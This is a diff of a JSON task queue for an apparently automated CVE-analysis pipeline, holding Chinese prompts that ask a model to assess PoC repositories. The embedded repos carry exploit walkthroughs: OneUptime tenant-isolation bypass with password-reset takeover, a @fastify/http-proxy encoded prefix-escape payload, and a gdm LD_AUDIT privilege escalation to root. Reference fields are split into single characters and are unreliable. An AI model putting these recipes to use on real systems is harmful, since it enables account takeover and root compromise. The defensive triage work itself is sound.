代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 0,
+    "retry_count": 2,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
-    "error_type": null,
-    "last_error": null,
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
     "created_at": 1796015840.024247,
-    "last_attempt": 0,
-    "next_attempt": 1796061113.758314,
+    "last_attempt": 1796112650.3062162,
+    "next_attempt": 1796112670.857946,
     "metadata": {},
     "task_id": "task_CVE-2026-97152_1796015840",
     "required_result_fields": [
@@ -2061,17 +2061,104 @@
   {
     "cve_id": "CVE-2026-30956",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-30956\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"OneUptime is a solution for monitoring and managing online services. Prior to 10.0.21, a low\\u2011privileged user can bypass authorization and tenant isolation in OneUptime v10.0.20 and earlier by sending a forged is-multi-tenant-query header together with a controlled projectid header. Because the server trusts this client-supplied header, internal permission checks in BasePermission are skipped and tenant scoping is disabled. This allows attackers to access project data belonging to other tenants, read sensitive User fields via nested relations, leak plaintext resetPasswordToken, and reset the victim\\u2019s password and fully take over the account. This results in cross\\u2011tenant data exposure and full account takeover. This vulnerability is fixed in 10.0.21.\", \"\\u6807\\u9898: OneUptime < 10.0.21 \\u591a\\u79df\\u6237\\u9694\\u79bb\\u7ed5\\u8fc7\\u4e0e\\u8d26\\u6237\\u63a5\\u7ba1\\u6f0f\\u6d1e\"], \"published_date\": \"2026-03-10T18:18:54.587\", \"last_modified_date\": \"2026-10-07T08:10:00.200\", \"cvss_score\": 9.9, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"O\", \"n\", \"e\", \"U\", \"p\", \"t\", \"i\", \"m\", \"e\", \"/\", \"o\", \"n\", \"e\", \"u\", \"p\", \"t\", \"i\", \"m\", \"e\", \"/\", \"r\", \"e\", \"l\", \"e\", \"a\", \"s\", \"e\", \"s\", \"/\", \"t\", \"a\", \"g\", \"/\", \"1\", \"0\", \".\", \"0\", \".\", \"2\", \"1\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"O\", \"n\", \"e\", \"U\", \"p\", \"t\", \"i\", \"m\", \"e\", \"/\", \"o\", \"n\", \"e\", \"u\", \"p\", \"t\", \"i\", \"m\", \"e\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"H\", \"S\", \"A\", \"-\", \"r\", \"5\", \"v\", \"6\", \"-\", \"2\", \"5\", \"9\", \"9\", \"-\", \"9\", \"g\", \"3\", \"m\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/9b9ef8526b08049d5298087f0bbfa6e3/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 Erdembileg Ariunbold\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/9b9ef8526b08049d5298087f0bbfa6e3/README.md\n---\n# CVE-2026-30956 - OneUpTime Improper Authorization\n\nOneUptime authorization bypass and cross-tenant account takeover for versions\nbefore `10.0.21`.\n\n## Vulnerability\n\nOneUptime trusted the client-controlled `is-multi-tenant-query` header. An\nauthenticated low-privileged user could send:\n\n```http\nis-multi-tenant-query: true\nprojectid: <attacker-project-id>\n```\n\nThis caused authorization and tenant-isolation checks to be skipped for\nmulti-tenant queries. The attacker could then query projects belonging to\nother tenants and modify them.\n\nThe `Project.createdByUser` relation could also expose sensitive `User` fields,\nincluding `resetPasswordToken`. Since reset tokens were stored in plaintext,\nthe token could be submitted to `/api/identity/reset-password` to set a new\npassword and log in as the victim.\n\n## Impact\n\n- Cross-tenant project and user-data exposure\n- Unauthorized modification of other tenants’ projects\n- Exposure of password hashes and plaintext reset tokens\n- Potential account takeover\n\n## Severity\n\n**CVSS 3.1: 9.9 Critical**\n\n`CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H`\n\n**CWE:** CWE-285 (Improper Authorization), CWE-862 (Missing Authorization)\n\n## Research note\n\nAt the time of testing, I verified this vulnerability against OneUptime’s\nremote environment. It was quite extraordinary for me to observe many users’\nemail addresses and the ability to trigger password resets. I did not reset\nany real user’s password or otherwise modify real users’ accounts.\n```\nHi everyone,\n\nI believe this vulnerability is quite severe and should be addressed as soon\nas possible, as it is still remotely exploitable on OneUptime. I would\nappreciate it if this issue could be resolved promptly to protect users from\nunexpected incidents. I would be happy to answer any questions.\n\nThank you.\n```\n\n## Screenshots\n\nAdd screenshots from the authorized research report here:\n\n### Cross-tenant project read\n\n<!-- Screenshot placeholder: project list showing another tenant's project. -->\n\n\n### Sensitive field exposure\n\n<!-- Screenshot placeholder: redacted response showing email/resetPasswordToken. -->\n\n\n### Account takeover validation\n\n<!-- Screenshot placeholder: synthetic victim login after the password reset. -->\n\n## Usage\n\nRequirements: Python 3.9+ and a local OneUptime `10.0.20` instance.\n\n```bash\npython3 poc.py --base-url http://127.0.0.1:18080\n```\n\nThe script creates synthetic victim/attacker accounts and projects, verifies\nthe `is-multi-tenant-query` bypass, reads and changes the victim project, leaks\nthe reset token, verifies account takeover, and restores state by default.\n\nUse `--json` for JSON output, `--no-restore` to keep changes, and\n`--allow-remote` only for an authorized non-local test target.\n\nRun the vulnerable image with the official OneUptime Docker Compose setup and\nset `APP_TAG=10.0.20`.\n\n## Remediation\n\nUpgrade to `10.0.21` or newer. Do not use client-supplied headers to decide\nwhether authorization or tenant isolation should be bypassed. Rotate exposed\ncredentials and invalidate affected sessions.\n\n## References\n\n- [GHSA-r5v6-2599-9g3m](https://github.com/advisories/GHSA-r5v6-2599-9g3m)\n- [OneUptime 10.0.21](https://github.com/OneUptime/oneuptime/releases/tag/10.0.21)\n- [CVE-2026-30956](https://nvd.nist.gov/vuln/detail/CVE-2026-30956)\n\n\n---\n/tmp/9b9ef8526b08049d5298087f0bbfa6e3/poc.py\n---\n#!/usr/bin/env python3\n\"\"\"Minimal local PoC for CVE-2026-30956.\"\"\"\n\nimport argparse\nimport ipaddress\nimport json\nimport secrets\nimport sys\nfrom urllib.error import HTTPError, URLError\nfrom urllib.parse import urlparse\nfrom urllib.request import Request, urlopen\n\n\nHEADER = \"is-multi-tenant-query\"\n\n\nclass PoCError(RuntimeError):\n    pass\n\n\ndef typed(value):\n    return {\"_type\": \"HashedString\", \"value\": value}\n\n\ndef value(item):\n    return item.get(\"value\") if isi\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
+    "retry_count": 2,
+    "max_retries": 5,
+    "priority": 2,
+    "status": "pending",
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
+    "created_at": 1796061113.638204,
+    "last_attempt": 1796112650.3089623,
+    "next_attempt": 1796112672.5702994,
+    "metadata": {},
+    "task_id": "task_CVE-2026-30956_1796061113",
+    "required_result_fields": [
+      "poc_available",
+      "condition",
+      "fix",
+      "risk_level",
+      "summary",
+      "attack_vector",
+      "affected_component",
+      "poison",
+      "markdown",
+      "repo_name",
+      "repo_url",
+      "cve_url"
+    ]
+  },
+  {
+    "cve_id": "CVE-2026-120213",
+    "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-120213\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"@fastify/http-proxy is a Fastify plugin that proxies HTTP requests to an upstream server under a configured prefix. In versions 9.0.0 through 11.6.5, when an application uses parameterized prefix and rewritePrefix options to pin clients to a fixed upstream path, the plugin substitutes URL-decoded route parameters into rewritePrefix without re-encoding them. A parameter value that encodes a path separator together with a fragment or query delimiter therefore decodes into real separators and delimiters that inject extra upstream path segments and strip the mandatory suffix the rewritePrefix was meant to enforce, without using any dot-dot traversal. An unauthenticated remote attacker can use this to reach upstream locations outside the intended prefix, leading to path-restriction bypass and, depending on the upstream, server-side request forgery or authorization bypass in the proxied service. The issue is fixed in @fastify/http-proxy 11.6.6, and users should upgrade to 11.6.6 or later. There is no workaround other than upgrading.\", \"\\u6807\\u9898: http-proxy\\u524d\\u7f00\\u7ed5\\u8fc7\"], \"published_date\": \"2026-11-02T11:17:31.137\", \"last_modified_date\": \"2026-11-02T17:17:39.467\", \"cvss_score\": 9.1, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"c\", \"n\", \"a\", \".\", \"o\", \"p\", \"e\", \"n\", \"j\", \"s\", \"f\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"-\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \".\", \"h\", \"t\", \"m\", \"l\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"f\", \"a\", \"s\", \"t\", \"i\", \"f\", \"y\", \"/\", \"f\", \"a\", \"s\", \"t\", \"i\", \"f\", \"y\", \"-\", \"h\", \"t\", \"t\", \"p\", \"-\", \"p\", \"r\", \"o\", \"x\", \"y\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"H\", \"S\", \"A\", \"-\", \"h\", \"3\", \"v\", \"p\", \"-\", \"4\", \"j\", \"f\", \"r\", \"-\", \"v\", \"3\", \"6\", \"4\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] CVE-2026-120213 - vulnerability database | Vulners.com\n [description] Nov 2, 2026 · Data Build on a solid foundation with Vulners data We provide the essential building blocks for cybersecurity solutions with comprehensive, structured, and constantly updated vulnerability and exploits data\n [link] https://vulners.com/cve/CVE-2026-120213\n [webpage 0 end]\n[webpage 1 begin] [title] CVE-2026-120213 : Path Restriction Bypass Vulnerability in ...\n [description] Nov 2, 2026 · Learn about the path restriction bypass vulnerability in @fastify/http-proxy that allows unauthorized access. CVE-2026-120213 details.\n [link] https://securityvulnerability.io/vulnerability/CVE-2026-120213\n [webpage 1 end]\n[webpage 2 begin] [title] CVE-2026-120213 - Vulnerability Details - OpenCVE\n [description] Nov 2, 2026 · Because no authentication or privileged state is required to exploit the flaw, the risk is significant for any exposed proxy service. Generated by OpenCVE AI on November 2, 2026 at 11:51 UTC.\n [link] https://app.opencve.io/cve/CVE-2026-120213\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-120213: Improper Limitation of a Pathname to a ...\n [description] Nov 2, 2026 · CVE-2026-120213: Improper Limitation of a Pathname to a Restricted Directory. View severity, references, and remediation details from Rapid7.\n [link] https://www.rapid7.com/db/vulnerabilities/cve-2026-120213/\n [webpage 3 end]\n[webpage 4 begin] [title] GitHub - 0xMarcio/pocindex: Search public CVE proof-of ...\n [description] 2 days ago · PoC Index: Search public CVE proof-of-concept exploits from GitHub, Nuclei, ExploitDB, Metasploit and Vulhub, with CVSS, EPSS and CISA KEV context. Find exploits by CVE, vendor, product or keyword. Compare CVSS severity, EPSS exploitation scores and CISA known-exploited status.\n [link] https://github.com/0xMarcio/pocindex\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/1dad44b5282e392d4ba8d88eabd7b3ec/CITATION.cff\n---\ncff-version: 1.2.0\ntype: software\ntitle: \"CVE-2026-120213 — @fastify/http-proxy prefix escape\"\nauthors:\n  - family-names: Lê\n    given-names: Hiếu\n    alias: googlesky\nversion: 1.0.0\ndate-released: 2026-12-01\nlicense: MIT\nrepository-code: \"https://github.com/googlesky/CVE-2026-120213\"\n\n\n---\n/tmp/1dad44b5282e392d4ba8d88eabd7b3ec/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 Lê Hiếu\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/1dad44b5282e392d4ba8d88eabd7b3ec/Makefile\n---\n.PHONY: lab poc clean\nlab:\n\tpodman build -t cve-2026-120213:vuln lab\npoc:\n\tpodman build -t cve-2026-120213-poc:local -f poc/Dockerfile poc\nclean:\n\tpodman rm -f cve120213-vuln cve120213-fixed >/dev/null 2>&1 || true\n\n\n---\n/tmp/1dad44b5282e392d4ba8d88eabd7b3ec/README.md\n---\n# CVE-2026-120213 — @fastify/http-proxy prefix escape\n\n| | |\n|---|---|\n| **CVE** | CVE-2026-120213 (GHSA-h3vp-4jfr-v364) |\n| **Component** | @fastify/http-proxy — parameterized `prefix` / `rewritePrefix` |\n| **Affected** | 9.0.0 through 11.6.5 |\n| **Fixed in** | 11.6.6 |\n| **CWE** | CWE-22 path traversal; CWE-436 interpretation conflict |\n| **Impact** | Path-restriction bypass, SSRF or authorization bypass in the upstream |\n| **Vector** | Unauthenticated HTTP request to the proxy |\n| **Trigger** | Route parameter encoding a path separator plus `#` or `?` |\n| **Credit** | @Panelv4 (reporter), @UlisesGascon and @mcollina (remediation) |\n\nThe proxy substituted URL-decoded route parameters into `rewritePrefix` without\nre-encoding them. A parameter containing `%2f` and `%23` decoded into a real\nseparator and fragment delimiter, injecting upstream path segments and dropping\nthe mandatory suffix the rewrite was meant to enforce. The fix re-encodes the\nparameter before substitution.\n\n## 1. Root cause\nWith `prefix: '/tenants/:tenantId/public-avatar'` and\n`rewritePrefix: '/:tenantId/public-avatar'`, a request to\n`/tenants/admin%2fmaster-keys%23/public-avatar` forwarded:\n```\nGET /admin/master-keys       (vulnerable: '/public-avatar' suffix stripped)\n```\nThe decoded `tenantId` became `admin/master-keys#`, and the `#` truncated the\nupstream path. The fixed build re-encodes it to `admin%2Fmaster-keys%23`, leaving\n`GET /admin%2Fmaster-keys%23/public-avatar` with the suffix intact.\n\n## 2. Reproduction environment\nOne Podman image `cve-2026-120213:vuln`, mode selected by `MODE` (vuln / fixed).\nA faithful Node harness models the decoded vs re-encoded substitution using the\nadvisory's exact request; an HTTP service runs the chosen mode. Bounded 2 CPU /\n4 GB on `cve120213lab`.\n\n## 3. Running the environment\n```bash\npodman build -t cve-2026-120213:vuln lab\npodman build -t cve-2026-120213-poc:local -f poc/Dockerfile poc\npodman network create cve120213lab\n# run one container per MODE, then use poc/ or exploit/\n```\n\n## 4. The PoC\n`poc/poc.py` and standalone `exploit/exploit.py` are stdlib-only, take the target\nvia argument, and report whether the suffix was stripped. Exit 1 on confirmed\nescape, 0 on safe build, 2 unreachable.\n\n## 5. Expected results\n| mode | result |\n|---|---|\n| vuln | `upstream=/admin/master-keys`, `SUFFIX_STRIPPED=true` |\n| fixed | `upstream=/admin%2Fmaster-keys%23/public-avatar`, `SUFFIX_STRIPPED=false` |\n\n## 6. Environment preconditions\nThe application must use parameterized `prefix` and `rewritePrefix` to pin\nclients to a fixed upstream path — a documented configuration pattern.\n\n## 7. Additional findings\nRe-encoding preserves the suffix for both `%23` (fragment) and `%3f` (query)\nvariants; no other substitution leaves decoded parameters raw. `evidence/0day-sweep.txt`.\n\n## 8. Repository layout\n`README.md`, `LICENSE`, `CITATION.cff`, `SECURITY.md`, `.gitignore`, `Makefile`,\n`poc/`, `exploit/`, `lab/`, `evidence/`.\n\n## 9. References\n- https://www.cve.org/CVERecord?id=CVE-2026-120213\n- https://github.com/fastify/fastify-http-proxy/security/advisories/GHSA-h3vp-4jfr-v364\n- https://github.com/fastify/fastify-http-proxy/releases/tag/v11.6.6\n\n\n---\n/tmp/1dad44b\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
+    "retry_count": 1,
+    "max_retries": 5,
+    "priority": 2,
+    "status": "pending",
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
+    "created_at": 1796112640.349018,
+    "last_attempt": 1796112650.3252814,
+    "next_attempt": 1796112660.1199245,
+    "metadata": {},
+    "task_id": "task_CVE-2026-120213_1796112640",
+    "required_result_fields": [
+      "poc_available",
+      "condition",
+      "fix",
+      "risk_level",
+      "summary",
+      "attack_vector",
+      "affected_component",
+      "poison",
+      "markdown",
+      "repo_name",
+      "repo_url",
+      "cve_url"
+    ]
+  },
+  {
+    "cve_id": "CVE-2026-133445",
+    "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-133445\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"In gdm3 before 51.2, an improper privilege management vulnerability allows an unprivileged local attacker with an active GDM graphical session to execute arbitrary code as root by supplying a malicious environment variable during session reauthentication.\", \"\\u6807\\u9898: GDM \\u91cd\\u8ba4\\u8bc1\\u73af\\u5883\\u53d8\\u91cf\\u63d0\\u6743\\u6f0f\\u6d1e\"], \"published_date\": \"2026-11-25T22:17:16.777\", \"last_modified_date\": \"2026-11-25T22:17:16.777\", \"cvss_score\": null, \"severity\": null, \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"l\", \"a\", \"b\", \".\", \"g\", \"n\", \"o\", \"m\", \"e\", \".\", \"o\", \"r\", \"g\", \"/\", \"G\", \"N\", \"O\", \"M\", \"E\", \"/\", \"g\", \"d\", \"m\", \"/\", \"-\", \"/\", \"c\", \"o\", \"m\", \"m\", \"i\", \"t\", \"/\", \"e\", \"f\", \"4\", \"0\", \"a\", \"a\", \"4\", \"6\", \"c\", \"4\", \"a\", \"0\", \"d\", \"1\", \"2\", \"9\", \"9\", \"f\", \"0\", \"8\", \"8\", \"2\", \"f\", \"f\", \"9\", \"e\", \"f\", \"6\", \"1\", \"4\", \"7\", \"d\", \"7\", \"7\", \"4\", \"5\", \"b\", \"8\", \"6\", \"b\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"l\", \"a\", \"b\", \".\", \"g\", \"n\", \"o\", \"m\", \"e\", \".\", \"o\", \"r\", \"g\", \"/\", \"G\", \"N\", \"O\", \"M\", \"E\", \"/\", \"g\", \"d\", \"m\", \"/\", \"-\", \"/\", \"m\", \"e\", \"r\", \"g\", \"e\", \"_\", \"r\", \"e\", \"q\", \"u\", \"e\", \"s\", \"t\", \"s\", \"/\", \"4\", \"2\", \"9\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/121623cae7525b4d043364bd2eb9614c/README.md\n---\n# (CVE-2026-133445) gdmoo gdm Local Privilege Escalation (nday) \n\n<img src=\"https://raw.githubusercontent.com/piratemoo/CVE-2026-13345-nday-gdmoo/refs/heads/main/gdmooooo.gif\" width=\"500\" height=\"350\">\n\nUbuntu's gdm login lets you drop a file in your home folder called **`.pam_environment`**. Anything put there gets loaded as an environment variable when you log in and gdm reads that file. Users shouldn't have the capability to set environment variables for their own login process - hence the issue. \n\nOne of the variables is **`LD_AUDIT`** which tells the dynamic linker *\"before you run any program, load this library first.\"* If you set that variable to your own `.so` (shared object) file, that gets loaded into whatever process the variable sets, which can be abused if that process is owned by **root**.\n\ngdm has a D-Bus call named **`OpenReauthenticationChannel`** that exists mainly so lock screens can re-check your password. When it runs, gdm spawns a helper process as root and that helper inherits the environment gdm saved from your session.\n\nYour session environment came from your login session and your login environment came from the **`.pam_environment`** file you control.\n\ngdm loads those `.so` files through the PAM environment like this:\n\n1. Write the evil `.so` somewhere, then write **`LD_AUDIT`** pointing it to **`.pam_environment`**.\n2. Log out/log back in so gdm saves the poisoned environment as *yours*.\n3. Call the reauthentication D-Bus method for your own user, as is the normal use case.\n4. GDM spawns the root helper and the helper's loader sees your variable, loads the `.so` and your code **run as root**.\n\nThe `.so` has a function called **`LA_PREINIT`** which the linker automatically runs when it loads and checks if root. If the answer is yes, it forks, steals the text console you're sitting on so the shell shows up there and swaps itself for a **shell** and GGs :)\n\nHere is a lovely Taylor Swift song for ya'll\n\n[Taylor Swift - Anti-Hero](https://youtu.be/b1kbLwvqugk)\n\nTo Compile: \n```gcc -D_GNU_SOURCE -DBUILD_PRELOAD 